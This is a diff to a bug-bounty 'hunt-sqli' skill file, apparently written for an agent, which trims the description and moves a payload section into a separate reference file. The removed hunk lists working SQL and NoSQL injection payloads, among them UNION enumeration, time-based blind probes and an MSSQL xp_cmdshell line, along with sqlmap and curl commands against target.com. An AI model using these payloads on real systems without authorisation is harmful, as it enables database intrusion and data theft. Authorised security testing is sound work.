@@ -1,6 +1,7 @@
 ---
 name: hunt-sqli
-description: Hunting skill for sqli vulnerabilities. Built from 12 public bug bounty reports including modern NoSQL injection (Rocket.Chat CVE-2021-22911 MongoDB $regex, Mongoose ORM CVE-2024-53900 $where bypass), modern ORM raw-fragment SQLi (Django CVE-2024-42005, Sequelize GHSA-wrh9-cjv3-2hpw), second-order SOQL injection (HackerOne Salesforce), time-based blind SQLi in GraphQL resolvers, and SQLi on OIDC-proxy backends. Use when hunting SQLi on any target. Dedicated NoSQL operator injection (MongoDB/CouchDB $where/$regex/$ne) is owned by `hunt-nosqli`; this file carries only the adjacent ORM/WAF context. Use `triage-validation` for the severity gate.
+description: "Use when hunting SQL injection."
+version: 1.1.0
 sources: github, hackerone_public, github_security_advisories, snyk_research, sonarsource_research
 report_count: 29
 ---
@@ -128,117 +129,6 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
    - Stacked queries for RCE (MSSQL `xp_cmdshell`)
 
 10. **Document the full chain** — Capture Burp repeater request/response, sqlmap output, and proof of data extraction (non-sensitive fields only for report).
-
----
-
-## Payload & Detection Patterns
-
-**Initial Error-Based Probes:**
-```sql
-'
-''
-`
-')
-"))
-' OR '1'='1
-' OR 1=1--
-" OR 1=1--
-' OR 1=1#
-admin'--
-```
-
-**Boolean-Based Blind:**
-```sql
-' AND 1=1--   (true condition)
-' AND 1=2--   (false condition)
-' AND SUBSTRING(version(),1,1)='5'--
-1 AND (SELECT COUNT(*) FROM users) > 0--
-```
-
-**Time-Based Blind:**
-```sql
--- MySQL
-' AND SLEEP(5)--
-1; SELECT SLEEP(5)--
-
--- PostgreSQL  
-'; SELECT pg_sleep(5)--
-1 AND (SELECT 1 FROM pg_sleep(5))--
-
--- MSSQL
-'; WAITFOR DELAY '0:0:5'--
-1; EXEC xp_cmdshell('ping -n 5 127.0.0.1')--
-
--- SQLite
-' AND (SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(300000000/2)))))==1--
-```
-
-**UNION-Based (enumerate columns first):**
-```sql
-' ORDER BY 1--
-' ORDER BY 2--
-' ORDER BY 10--   (find column count via error)
-' UNION SELECT NULL--
-' UNION SELECT NULL,NULL--
-' UNION SELECT NULL,NULL,NULL--
-' UNION SELECT 1,database(),3--
-' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables WHERE table_schema=database()--
-```
-
-**NoSQL Injection (MongoDB):**
-```javascript
-// JSON body injection
-{"username": {"$gt": ""}, "password": {"$gt": ""}}
-{"username": {"$regex": ".*"}, "password": {"$regex": ".*"}}
-{"$where": "this.username == this.password"}
-
-// Query string injection
-username[$ne]=invalid&password[$ne]=invalid
-username[$regex]=.*&password[$regex]=.*
-```
-
-**PHP Hash/Array Injection:**
-```
-# Replace scalar with array
-param[key]=value
-param[$gt]=0
-param[$ne]=null
-```
-
-**Grep patterns for JS source hunting:**
-```bash
-# Find unsanitized query construction in JS
-grep -r "query\s*+=" src/
-grep -r "WHERE.*\+" src/
-grep -r "\.find({" src/ | grep -v "sanitize\|escape"
-grep -rE "db\.query\(.*\+" src/
-```
-
-**curl time-based detection:**
-```bash
-# Baseline
-curl -o /dev/null -s -w "%{time_total}\n" "https://target.com/search?q=test"
-
-# Inject
-curl -o /dev/null -s -w "%{time_total}\n" "https://target.com/search?q=test' AND SLEEP(5)--"
-
-# SQLMap quick scan
-sqlmap -u "https://target.com/search?q=test" --dbs --level=3 --risk=2 --batch
-
-# SQLMap with POST
-sqlmap -u "https://target.com/api/filter" --data="category=electronics&sort=price" --dbs --batch
-
-# SQLMap with cookie auth
-sqlmap -u "https://target.com/admin/report" --cookie="session=TOKEN" --dbs --batch --level=5
-```
-
-**Burp Intruder payload list for column enumeration:**
-```
-§1§
-§1§,§1§
-§1§,§1§,§1§
-§1§,§1§,§1§,§1§
-```
 
 ---
 
@@ -412,6 +302,13 @@ The following real, verified bug-bounty / CVE / coordinated-disclosure cases ext
     - Year: 2023 — Mozilla H1 bounty (amount redacted in disclosure)
 
 ---
+
+
+## Reference index
+
+| Topic | File |
+|---|---|
+| Payload & Detection Patterns | [references/payloads.md](references/payloads.md) |
 
 ## Related Skills & Chains
 
